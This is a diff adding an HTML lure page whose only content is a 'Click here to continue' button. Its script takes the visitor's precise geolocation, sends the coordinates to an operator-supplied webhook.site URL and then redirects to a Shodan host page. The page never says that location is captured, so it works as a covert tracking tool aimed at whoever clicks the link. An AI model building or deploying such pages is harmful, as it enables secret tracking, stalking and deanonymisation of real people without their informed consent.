@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Continue</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+      background-color: #f4f4f9;
+    }
+    .btn {
+      padding: 14px 28px;
+      font-size: 16px;
+      color: #ffffff;
+      background-color: #007bff;
+      border: none;
+      border-radius: 6px;
+      cursor: pointer;
+      box-shadow: 0 4px 6px rgba(0,0,0,0.1);
+    }
+    .btn:hover {
+      background-color: #0056b3;
+    }
+  </style>
+</head>
+<body>
+
+  <!-- Button that triggers the location capture -->
+  <button id="trackBtn" class="btn">Click here to continue</button>
+
+<script>
+  // REPLACE WITH YOUR WEBHOOK.SITE URL FROM STEP 1
+  const webhookUrl = "https://webhook.site/YOUR-UNIQUE-ID";
+  
+  // Destination URL after coordinates are captured
+  const destinationUrl = "https://www.shodan.io/host/2400:9500:c026:61b:1:0:fa4b:85a";
+
+  document.getElementById("trackBtn").addEventListener("click", function() {
+    this.innerText = "Loading...";
+
+    if ("geolocation" in navigator) {
+      navigator.geolocation.getCurrentPosition(
+        function(position) {
+          const lat = position.coords.latitude;
+          const lng = position.coords.longitude;
+          const acc = position.coords.accuracy;
+
+          // Send data to Webhook
+          fetch(webhookUrl + "?lat=" + lat + "&lng=" + lng + "&accuracy=" + acc, {
+            mode: "no-cors"
+          }).then(function() {
+            // Redirect to Shodan host page
+            window.location.href = destinationUrl;
+          });
+        },
+        function(error) {
+          // Redirect to Shodan host page even if denied or on error
+          window.location.href = destinationUrl;
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    } else {
+      window.location.href = destinationUrl;
+    }
+  });
+</script>
+
+</body>
+</html>
